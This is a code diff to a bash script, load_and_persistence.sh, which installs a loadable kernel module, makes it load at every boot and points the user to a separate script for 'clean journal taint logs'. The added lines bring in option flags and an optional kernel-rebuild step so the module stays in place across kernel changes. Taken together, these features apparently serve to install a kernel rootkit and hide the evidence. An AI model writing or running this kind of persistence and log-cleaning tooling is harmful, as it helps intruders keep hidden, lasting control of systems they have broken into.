@@ -22,6 +22,21 @@ if [ "$(cat /proc/sys/kernel/modules_disabled)" -eq 1 ]; then
 fi
 
 
+
+KERNEL_PERSIST=0
+PERSIST_YES=0
+
+while [[ $# -gt 0 ]]; do
+    case "$1" in
+        --persist-kernel|-k) KERNEL_PERSIST=1; shift ;;
+        --yes|-y) PERSIST_YES=1; shift ;;
+        -h|--help)
+            echo "Usage: sudo bash load_and_persistence.sh [--persist-kernel] [--yes]"
+            exit 0 ;;
+        *) echo "unknown option: $1" >&2; exit 1 ;;
+    esac
+done
+
 read -p "Enter the directory of the LKM: " LKM_DIR
 if [ ! -d "$LKM_DIR" ]; then
     echo "[!] Directory '$LKM_DIR' not found."
@@ -73,3 +88,13 @@ fi
 echo "[*] Module installed, loaded, and set to load on boot."
 
 echo "[*] Now run 'sudo bash scripts/journal.sh' for clean journal taint logs"
+
+if [[ "$KERNEL_PERSIST" == "1" ]]; then
+    if [[ -f "$LKM_DIR/kernel-rebuild.sh" ]]; then
+        kr_args=(--install --name "$MODULE_NAME")
+        [[ "$PERSIST_YES" == "1" ]] && kr_args+=(--yes)
+        bash "$LKM_DIR/kernel-rebuild.sh" "${kr_args[@]}"
+    else
+        echo "[!] kernel-rebuild.sh no encontrado en $LKM_DIR; no se instala la persistencia por cambio de kernel"
+    fi
+fi
